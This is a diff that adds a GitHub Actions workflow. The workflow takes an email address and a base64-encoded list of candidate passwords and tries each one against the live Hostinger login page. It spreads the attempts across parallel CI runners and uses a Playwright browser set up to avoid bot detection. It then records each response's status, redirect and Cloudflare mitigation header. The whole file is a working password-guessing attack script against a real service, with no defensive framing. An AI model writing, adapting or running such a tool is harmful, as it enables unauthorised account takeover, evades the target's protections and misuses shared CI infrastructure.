@@ -1,0 +1,79 @@
+name: matrix-login
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        required: true
+      b64cands:
+        required: true
+jobs:
+  setup:
+    runs-on: ubuntu-latest
+    outputs:
+      matrix: ${{ steps.gen.outputs.matrix }}
+    steps:
+      - id: gen
+        env:
+          B64: ${{ inputs.b64cands }}
+        run: |
+          python3 - <<'PY' >> $GITHUB_OUTPUT
+          import base64,json,os
+          cands=base64.b64decode(os.environ['B64']).decode().splitlines()
+          m=[{"i":i,"p":base64.b64encode(c.encode()).decode()} for i,c in enumerate(cands)]
+          print("matrix="+json.dumps(m))
+          PY
+  leg:
+    needs: setup
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      max-parallel: 8
+      fail-fast: false
+      matrix:
+        leg: ${{ fromJson(needs.setup.outputs.matrix) }}
+    steps:
+      - name: probe
+        env:
+          LOGIN_EMAIL: ${{ inputs.email }}
+          LEG_I: ${{ matrix.leg.i }}
+          LEG_P: ${{ matrix.leg.p }}
+        run: |
+          echo "LEG $LEG_I START $(date -u +%H:%M:%S)"
+          pip install -q playwright 2>/dev/null
+          cat > /tmp/pw.py <<'PY'
+          import re, time, os, json, base64, traceback
+          from playwright.sync_api import sync_playwright
+          email=os.environ['LOGIN_EMAIL']; idx=int(os.environ['LEG_I'])
+          pw=base64.b64decode(os.environ['LEG_P']).decode()
+          def chrome():
+              for p in ['/usr/bin/google-chrome','/usr/bin/google-chrome-stable','/usr/bin/chromium','/usr/bin/chromium-browser']:
+                  if os.path.exists(p): return p
+          try:
+              with sync_playwright() as p:
+                  exe=chrome()
+                  b=p.chromium.launch(headless=False, executable_path=exe, args=['--no-sandbox','--disable-blink-features=AutomationControlled','--use-angle=swiftshader','--enable-unsafe-swiftshader','--ignore-gpu-blocklist','--enable-webgl','--lang=pt-BR'])
+                  ctx=b.new_context(locale='pt-BR', timezone_id='America/Sao_Paulo', viewport={'width':1280,'height':900}, extra_http_headers={'Accept-Language':'pt-BR,pt;q=0.9,en;q=0.8'})
+                  page=ctx.new_page()
+                  ok=False
+                  for trial in range(2):
+                      resp=page.goto('https://auth.hostinger.com/login', wait_until='domcontentloaded', timeout=60000)
+                      for i in range(10):
+                          if page.locator('input[name=email]').count() and 'momento' not in page.title().lower(): ok=True; break
+                          time.sleep(1.5)
+                      if ok: break
+                      time.sleep(5)
+                  if not ok:
+                      print('LEG', idx, 'CHAL_GET', resp.status, page.title()[:40], flush=True)
+                  else:
+                      page.fill('input[name=email]', email)
+                      page.fill('input[name=password]', pw)
+                      with page.expect_response(lambda r: r.request.method=='POST' and r.url.split('?')[0]=='https://auth.hostinger.com/login', timeout=45000) as ri:
+                          page.locator('#login-button, button[type=submit]').first.click()
+                      r=ri.value
+                      loc=r.headers.get('location','')
+                      print('LEG', idx, 'POST', r.status, 'LOC='+loc[:220], 'CFM='+r.headers.get('cf-mitigated',''), flush=True)
+                  b.close()
+          except Exception as e:
+              traceback.print_exc()
+          PY
+          xvfb-run -a python3 /tmp/pw.py
